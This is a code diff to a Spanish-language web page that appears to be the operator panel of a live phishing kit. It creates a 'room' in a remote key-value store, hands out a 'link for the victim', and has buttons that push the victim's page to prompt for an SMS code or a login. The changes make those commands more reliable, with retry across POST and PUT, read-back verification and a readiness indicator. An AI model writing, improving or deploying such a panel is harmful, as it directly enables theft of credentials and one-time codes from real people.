@@ -43,6 +43,7 @@ button:active{filter:brightness(.92)}
 .chip.rojo{background:var(--rojo);color:#fff}
 .estado{font-size:13px;color:#555;margin:10px 0 0}
 .estado b{color:var(--rojo)}
+.diag{font-size:12px;margin:8px 0 0;font-weight:600}
 </style>
 </head>
 <body>
@@ -101,10 +102,6 @@ async function nuevoBucket(){
   return null;
 }
 
-async function escribirPaso(p){
-  await fetch(KV("paso"), {method:"PUT", body:p});
-}
-
 async function leerPaso(){
   try{
     const r = await fetch(KV("paso") + "?t=" + Date.now(), {cache:"no-store"});
@@ -112,6 +109,16 @@ async function leerPaso(){
     const t = (await r.text()).trim();
     return t || null;
   }catch(e){ return null; }
+}
+
+async function escribirPaso(p){
+  const u = KV("paso");
+  for(const m of ["POST", "PUT"]){
+    try{ await fetch(u, {method: m, body: p}); }catch(e){ continue; }
+    const v = await leerPaso();
+    if(v === p) return true;
+  }
+  return false;
 }
 
 let idx = 0, timer, hechos = 0, esperando = false, ultimo = "login", pidiendo = false;
@@ -236,8 +243,8 @@ function copiar(){
 
 async function mandar(p){
   $("#est").textContent = "…";
-  try{ await escribirPaso(p); $("#est").textContent = p; }
-  catch(e){ $("#est").textContent = "error"; }
+  const ok = await escribirPaso(p);
+  $("#est").textContent = ok ? p + " ✓" : "fallo al escribir";
 }
 
 async function panel(){
@@ -245,7 +252,7 @@ async function panel(){
     $("#pantalla").innerHTML = "<h1>Creando sala…</h1><p class='sub'>Unos segundos.</p>";
     SALA = await nuevoBucket();
     if(!SALA){
-      $("#pantalla").innerHTML = "<h1>No se pudo crear la sala</h1><p class='sub'>Pulsa reintentar.</p><button onclick='location.reload()'>Reintentar</button>";
+      $("#pantalla").innerHTML = "<h1>No se pudo crear la sala</h1><p class='sub'>El servicio no responde.</p><button onclick='location.reload()'>Reintentar</button>";
       return;
     }
   }
@@ -256,6 +263,7 @@ async function panel(){
     <label>Enlace para la víctima</label>
     <div class="caja" id="salida">${base()}?s=${SALA}</div>
     <button id="copiar" onclick="copiar()">Copiar enlace</button>
+    <p class="diag" id="diag">Comprobando la sala…</p>
     <p class="estado">Último enviado: <b id="est">—</b></p>
     <div class="chips">
       <button class="chip" onclick="mandar('otp')">Código SMS</button>
@@ -266,6 +274,10 @@ async function panel(){
       <button class="chip" onclick="location.href='${base()}?admin'">Nueva sala</button>
     </div>
     <a class="enlace" target="_blank" href="${base()}?s=${SALA}&human">Abrir como víctima (prueba)</a>`;
+  const ok = await escribirPaso("login");
+  const d = $("#diag");
+  d.textContent = ok ? "sala lista ✓" : "la sala no responde ✗";
+  d.style.color = ok ? "#2e7d32" : "#c00";
 }
 
 document.addEventListener("input", e => {
